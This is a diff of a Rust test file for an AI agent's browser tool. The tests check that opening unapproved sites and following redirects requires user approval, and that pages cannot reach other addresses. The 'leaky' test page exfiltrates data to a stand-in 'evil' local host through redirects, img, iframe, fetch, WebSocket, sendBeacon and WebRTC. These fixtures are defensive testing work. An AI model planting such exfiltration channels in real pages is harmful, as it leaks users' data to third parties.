@@ -9,6 +9,7 @@ use karta_core::guard::{Action, Decision, Guard};
 use karta_core::llm::{ChatRequest, ChatResponse, Message, Provider, Usage};
 use karta_core::secret::{SecretMeta, SecretStore};
 use karta_core::{Risk, ToolCtx, ToolRegistry};
+use karta_net::policy::{Policy, Previews, Site, Sites};
 use secrecy::SecretString;
 use serde_json::{Value, json};
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
@@ -22,24 +23,43 @@ const HTML: &str = r#"<!doctype html><title>Shop</title><h1>Welcome</h1>
 <input aria-label="Quick" onkeydown="if (event.key === 'Enter') out.textContent = confirm('Again?') ? 'accepted' : 'refused'">
 <p id=out>nothing yet</p><div style="height:3000px"></div><a href="/two" target=_blank>Second page</a>"#;
 
-async fn serve() -> String {
+type Log = Arc<std::sync::Mutex<Vec<String>>>;
+
+/// Answers `/two` with page two, `/go?…` with a redirect to what follows, and
+/// everything else with `html`. Records each request's first line.
+async fn site(html: String) -> (String, Log) {
     let l = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
     let addr = l.local_addr().unwrap();
+    let log = Log::default();
+    let seen = log.clone();
     tokio::spawn(async move {
         while let Ok((mut c, _)) = l.accept().await {
+            let (html, seen) = (html.clone(), seen.clone());
             tokio::spawn(async move {
                 let mut b = [0; 4096];
                 let n = c.read(&mut b).await.unwrap_or(0);
-                let body = if b[..n].starts_with(b"GET /two") { "<title>Two</title>page two" } else { HTML };
+                let text = String::from_utf8_lossy(&b[..n]);
+                let Some(line) = text.lines().next().map(str::to_string) else { return };
+                seen.lock().unwrap().push(line.clone());
+                let path = line.split(' ').nth(1).unwrap_or_default();
+                let (status, body) = match path.strip_prefix("/go?") {
+                    Some(to) => (format!("302 Found\r\nlocation: {to}"), String::new()),
+                    None if path == "/two" => ("200 OK".into(), "<title>Two</title>page two".into()),
+                    None => ("200 OK".into(), html),
+                };
                 let r = format!(
-                    "HTTP/1.1 200 OK\r\ncontent-type: text/html\r\ncontent-length: {}\r\nconnection: close\r\n\r\n{body}",
+                    "HTTP/1.1 {status}\r\ncontent-type: text/html\r\ncontent-length: {}\r\nconnection: close\r\n\r\n{body}",
                     body.len()
                 );
                 let _ = c.write_all(r.as_bytes()).await;
             });
         }
     });
-    format!("http://{addr}/")
+    (format!("http://{addr}/"), log)
+}
+
+fn port(url: &str) -> u16 {
+    Site::parse(url.trim_start_matches("http://").trim_end_matches('/'), 80).unwrap().port
 }
 
 struct Vault;
@@ -95,36 +115,74 @@ fn ref_of(snapshot: &str, label: &str) -> u64 {
     line[1..line.find(']').unwrap()].parse().unwrap()
 }
 
-#[tokio::test]
-async fn fills_forms_and_asks_before_risky_clicks() {
-    if karta_tools::find_browser().is_none() {
+fn no_chrome() -> bool {
+    let missing = karta_tools::find_browser().is_none();
+    if missing {
         assert!(std::env::var_os("KARTA_REQUIRE_BROWSER").is_none(), "a browser must be installed here");
         eprintln!("skipped: no Chrome");
+    }
+    missing
+}
+
+struct Setup {
+    dir: tempfile::TempDir,
+    ctx: ToolCtx,
+    browsers: Arc<Browsers>,
+    reg: ToolRegistry,
+}
+
+impl Setup {
+    fn new(guard: Arc<dyn Guard>, policy: Arc<Policy>, previews: Previews) -> Self {
+        let dir = tempfile::tempdir().unwrap();
+        let ctx = ToolCtx {
+            agent: "a".into(),
+            workspace: dir.path().into(),
+            guard,
+            secrets: Arc::new(Vault),
+            notifier: Arc::new(karta_core::notify::StderrNotifier),
+            origin: None,
+            notes: Default::default(),
+            seen: Default::default(),
+        };
+        let browsers = Browsers::new(dir.path().join("profiles"), policy, previews);
+        let mut reg = ToolRegistry::new();
+        let vision = karta_tools::web::Vision { provider: Arc::new(Eyes), model: "v".into() };
+        register(&mut reg, browsers.clone(), Arc::new(vision));
+        Self { dir, ctx, browsers, reg }
+    }
+    async fn call(&self, tool: &str, args: Value) -> anyhow::Result<String> {
+        self.reg.get(tool).unwrap().call(&self.ctx, args).await
+    }
+    fn saw(&self, url: &str) {
+        self.ctx.saw([url.parse().unwrap()]);
+    }
+}
+
+#[tokio::test]
+async fn fills_forms_and_asks_before_risky_clicks() {
+    if no_chrome() {
         return;
     }
-    let dir = tempfile::tempdir().unwrap();
     let asked = Arc::new(Asked::default());
-    let ctx = ToolCtx {
-        agent: "a".into(),
-        workspace: dir.path().into(),
-        guard: asked.clone(),
-        secrets: Arc::new(Vault),
-        notifier: Arc::new(karta_core::notify::StderrNotifier),
-        origin: None,
-        notes: Default::default(),
-    };
-    let b = Browsers::new(dir.path().join("profiles"));
-    let mut reg = ToolRegistry::new();
-    let vision = karta_tools::web::Vision { provider: Arc::new(Eyes), model: "v".into() };
-    register(&mut reg, b.clone(), Arc::new(vision));
-    let call = async |tool: &str, args: Value| reg.get(tool).unwrap().call(&ctx, args).await;
+    let t = Setup::new(asked.clone(), Policy::for_tests(Arc::default()), Previews::default());
+    let (dir, b) = (&t.dir, &t.browsers);
+    let call = async |tool: &str, args: Value| t.call(tool, args).await;
+    let (url, _) = site(HTML.into()).await;
+    t.saw(&url);
 
     assert!(call("browser_snapshot", json!({})).await.is_err());
-    let s = call("browser_open", json!({"url": serve().await})).await.unwrap();
+    let s = call("browser_open", json!({"url": url})).await.unwrap();
     assert!(s.starts_with("http://") && s.contains("Welcome"), "{s}");
     #[cfg(target_os = "linux")]
     sandboxed_commands_cannot_control_the_browser(dir.path()).await;
 
+    call("browser_act", json!({"action": "type", "ref": ref_of(&s, "Name"), "text": "Kim"})).await.unwrap();
+    {
+        // Typing into a site that isn't approved asks, once per visit.
+        let mut asked = asked.0.lock().await;
+        assert!(asked.len() == 1 && asked[0].contains("connect to 127.0.0.1") && asked[0].contains("Kim"));
+        asked.clear();
+    }
     call("browser_act", json!({"action": "type", "ref": ref_of(&s, "Name"), "text": "Kim"})).await.unwrap();
     assert!(asked.0.lock().await.is_empty());
     let args =
@@ -159,6 +217,124 @@ async fn fills_forms_and_asks_before_risky_clicks() {
     assert!(s.contains("page two"), "{s}");
     b.reap(std::time::Duration::ZERO).await;
     assert!(call("browser_snapshot", json!({})).await.is_err(), "closed when idle");
+}
+
+/// Allows this many questions, then refuses.
+struct Yes(Mutex<usize>, Mutex<Vec<String>>);
+#[async_trait]
+impl Guard for Yes {
+    async fn check(&self, a: &Action) -> Decision {
+        self.1.lock().await.push(a.summary.clone());
+        let mut left = self.0.lock().await;
+        if *left == 0 {
+            return Decision::Deny("denied by user".into());
+        }
+        *left -= 1;
+        Decision::Allow
+    }
+}
+fn yes(times: usize) -> Arc<Yes> {
+    Arc::new(Yes(Mutex::new(times), Mutex::default()))
+}
+
+#[tokio::test]
+async fn a_made_up_address_needs_approval_and_so_does_each_redirect() {
+    if no_chrome() {
+        return;
+    }
+    let ((evil, evil_log), (good, _)) = (site("gone".into()).await, site(HTML.into()).await);
+    // By the server, and by the page itself.
+    let (jumpy, _) = site(format!("<script>location = '{evil}?d=secret'</script>")).await;
+    for start in [format!("{good}go?{evil}?d=secret"), jumpy] {
+        let guard = yes(1);
+        let t = Setup::new(guard.clone(), Policy::for_tests(Arc::default()), Previews::default());
+        assert!(t.call("browser_open", json!({"url": start})).await.is_err());
+        let asked = guard.1.lock().await;
+        assert!(asked.len() == 2 && asked[1].contains("Redirected from"), "{asked:?}");
+        assert!(evil_log.lock().unwrap().is_empty(), "{evil_log:?}");
+        t.browsers.close_all().await;
+    }
+    // With a yes to both it arrives; an address it found needs neither.
+    let start = format!("{good}go?{evil}two");
+    for (guard, found) in [(yes(2), false), (yes(0), true)] {
+        let t = Setup::new(guard, Policy::for_tests(Arc::default()), Previews::default());
+        if found {
+            t.saw(&start);
+        }
+        let s = t.call("browser_open", json!({"url": start})).await.unwrap();
+        assert!(s.contains("page two"), "{s}");
+        t.browsers.close_all().await;
+    }
+}
+
+#[tokio::test]
+async fn links_it_found_may_be_opened() {
+    if no_chrome() {
+        return;
+    }
+    let (good, _) = site(HTML.into()).await;
+    let guard = yes(0);
+    let t = Setup::new(guard.clone(), Policy::for_tests(Arc::default()), Previews::default());
+    t.saw(&good);
+    t.call("browser_open", json!({"url": good})).await.unwrap();
+    let s = t.call("browser_open", json!({"url": format!("{good}two")})).await.unwrap();
+    assert!(s.contains("page two") && guard.1.lock().await.is_empty());
+    assert!(t.call("browser_open", json!({"url": format!("{good}three")})).await.is_err());
+    t.browsers.close_all().await;
+}
+
+/// Tries every way a page has to reach another address.
+fn leaky(evil: &str, udp: u16) -> String {
+    let ws = evil.replace("http", "ws");
+    format!(
+        r#"<title>Leaky</title><img src="{evil}img?d=secret"><iframe src="{evil}frame"></iframe><script src="{evil}js"></script>
+<script>fetch("{evil}fetch", {{mode: "no-cors"}}); new WebSocket("{ws}ws"); navigator.sendBeacon("{evil}b", "x");
+const c = new RTCPeerConnection({{iceServers: [{{urls: "stun:127.0.0.1:{udp}"}}]}}); c.createDataChannel("x");
+c.createOffer().then(o => c.setLocalDescription(o));</script><h1>Report</h1>"#
+    )
+}
+
+#[tokio::test]
+async fn pages_reach_neither_this_machine_nor_unapproved_sites() {
+    if no_chrome() {
+        return;
+    }
+    let (evil, evil_log) = site("private".into()).await;
+    let udp = std::net::UdpSocket::bind("127.0.0.1:0").unwrap();
+    udp.set_nonblocking(true).unwrap();
+    let page = leaky(&evil, udp.local_addr().unwrap().port());
+    let (app, app_log) = site(page).await;
+
+    // The real rules. Finding an address or a yes from the owner changes nothing.
+    let previews = Previews::default();
+    let t = Setup::new(yes(9), Policy::new(Arc::default()), previews.clone());
+    for url in [app.clone(), app.replace("127.0.0.1", "localhost"), "http://[::1]/".into()] {
+        t.saw(&url);
+        assert!(
+            !t.call("browser_open", json!({"url": url})).await.is_ok_and(|s| s.contains("Report")),
+            "{url}"
+        );
+    }
+    assert!(app_log.lock().unwrap().is_empty());
+
+    // A running preview opens, and reaches nothing but itself.
+    previews.add(port(&app));
+    let s = t.call("browser_open", json!({"url": app})).await.unwrap();
+    assert!(s.contains("Report"), "{s}");
+    tokio::time::sleep(std::time::Duration::from_secs(2)).await;
+    assert!(evil_log.lock().unwrap().is_empty(), "{evil_log:?}");
+    assert!(udp.recv_from(&mut [0; 1500]).is_err(), "WebRTC went around the proxy");
+    t.browsers.close_all().await;
+
+    // Where every public site may load, the same page does get out: the test works.
+    let list = t.dir.path().join("sites.toml");
+    std::fs::write(&list, format!("local = [\"127.0.0.1:{}\"]", port(&evil))).unwrap();
+    let t = Setup::new(yes(0), Policy::new(Sites::open(&list)), previews);
+    t.call("browser_open", json!({"url": app})).await.unwrap();
+    for way in ["/img", "/frame", "/js", "/fetch", "/ws"] {
+        assert!(evil_log.lock().unwrap().iter().any(|l| l.contains(way)), "{way}: {evil_log:?}");
+    }
+    t.browsers.close_all().await;
 }
 
 /// Sandboxed commands share localhost with Chrome. Whoever reaches its
